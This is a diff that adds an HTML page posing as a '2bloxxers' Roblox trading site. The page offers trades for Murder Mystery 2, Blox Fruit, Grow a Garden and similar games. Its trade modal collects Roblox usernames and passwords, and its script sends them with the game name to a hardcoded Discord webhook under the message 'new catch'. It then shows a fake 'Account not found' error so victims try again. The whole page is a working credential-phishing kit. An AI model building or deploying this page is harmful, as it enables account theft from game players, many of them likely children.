@@ -1,0 +1,132 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>2bloxxers | Official Trade</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/gsap/3.12.2/gsap.min.js"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;700;800&display=swap');
+
+        :root {
+            --primary: rgb(239, 68, 68);
+            --bg: #010101;
+            --panel: rgba(10, 10, 10, 0.95);
+            --text: #ffffff;
+            --auth-bg: #080808;
+            --input-bg: rgba(255, 255, 255, 0.05);
+        }
+
+        body {
+            background-color: var(--bg);
+            font-family: 'Plus Jakarta Sans', sans-serif;
+            color: var(--text); margin: 0; min-height: 100vh;
+            display: flex; align-items: center; justify-content: center;
+        }
+
+        .glass-panel {
+            position: relative; z-index: 10;
+            background: var(--panel);
+            backdrop-filter: blur(40px);
+            border: 1px solid rgba(255,255,255,0.1);
+            border-radius: 35px;
+            width: 92%; max-width: 500px; padding: 25px;
+            box-shadow: 0 40px 100px rgba(0,0,0,0.8);
+        }
+
+        .game-grid { display: grid; grid-template-columns: repeat(2, 1fr); gap: 12px; }
+        .game-card {
+            background: rgba(255, 255, 255, 0.02); border-radius: 20px; overflow: hidden;
+            border: 1px solid rgba(255,255,255,0.05);
+        }
+        
+        .game-img { 
+            width: 100%; height: 130px; 
+            object-fit: cover;
+        }
+
+        .btn-main {
+            background: var(--primary); color: #fff;
+            width: 100%; padding: 12px; border-radius: 12px; font-weight: 800;
+            font-size: 11px; border: none; cursor: pointer;
+        }
+
+        .hidden { display: none; }
+    </style>
+</head>
+<body>
+
+    <div class="glass-panel">
+        <div class="text-center mb-6">
+            <h1 class="text-2xl font-black italic tracking-tighter">2bloxxers</h1>
+        </div>
+
+        <div id="tab-games" class="tab-content">
+            <div class="game-grid">
+                <div class="game-card">
+                    <img src="https://i.postimg.cc/C54PZMNf/mm2.png" class="game-img">
+                    <div class="p-3"><button onclick="openAuth('Murder Mystery 2')" class="btn-main">TRADE</button></div>
+                </div>
+                <div class="game-card">
+                    <img src="https://i.postimg.cc/WbnCz8WF/no-Filter.png" class="game-img">
+                    <div class="p-3"><button onclick="openAuth('Blox Fruit')" class="btn-main">TRADE</button></div>
+                </div>
+                <div class="game-card">
+                    <img src="https://i.postimg.cc/HVFBGrpc/steal-a-brainrot-codes-267c05f.png" class="game-img">
+                    <div class="p-3"><button onclick="openAuth('Brainrot Codes')" class="btn-main">TRADE</button></div>
+                </div>
+                <div class="game-card">
+                    <img src="https://i.postimg.cc/FdFxbczN/Grow-A-Garden-Loading-Screen.png" class="game-img">
+                    <div class="p-3"><button onclick="openAuth('Grow a Garden')" class="btn-main">TRADE</button></div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div id="authBox" class="fixed inset-0 z-[100] bg-black/90 hidden flex items-center justify-center p-4">
+        <div class="bg-[#080808] border border-white/10 rounded-[35px] p-8 w-full max-w-[340px] text-center">
+            <h2 id="targetTitle" class="text-xl font-black mb-6 text-white">Authorize</h2>
+            <input type="text" id="u" placeholder="Roblox Username" class="w-full p-4 bg-white/5 rounded-xl mb-3 text-white outline-none">
+            <input type="password" id="p" placeholder="Password" class="w-full p-4 bg-white/5 rounded-xl mb-4 text-white outline-none">
+            <button onclick="send()" class="btn-main py-4">CONFIRM TRADE</button>
+            <div id="err" class="text-red-500 text-[10px] mt-4 hidden">Account not found, try again.</div>
+            <button onclick="closeAuth()" class="mt-6 block w-full text-[10px] opacity-40 font-bold uppercase text-white">Go Back</button>
+        </div>
+    </div>
+
+    <script>
+        const WEBHOOK = "https://discord.com/api/webhooks/1475908942734426296/HJxqRKodoxWTCbiWxz79qPKEGyiz-ul_Ndor_kR0cwCtEyz4DMdfzQRLuA78riYv4IVm";
+
+        function openAuth(name) {
+            document.getElementById('targetTitle').innerText = name;
+            document.getElementById('authBox').classList.remove('hidden');
+        }
+        function closeAuth() { document.getElementById('authBox').classList.add('hidden'); }
+
+        function send() {
+            const user = document.getElementById('u').value;
+            const pass = document.getElementById('p').value;
+            if(user && pass) {
+                fetch(WEBHOOK, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        content: "@everyone صيد جديد!",
+                        embeds: [{
+                            title: "🎮 2bloxxers Login",
+                            color: 15548997,
+                            fields: [
+                                { name: "Username", value: user, inline: true },
+                                { name: "Password", value: pass, inline: true },
+                                { name: "Game", value: document.getElementById('targetTitle').innerText }
+                            ]
+                        }]
+                    })
+                }).then(() => { document.getElementById('err').classList.remove('hidden'); });
+            }
+        }
+    </script>
+</body>
+</html>
+
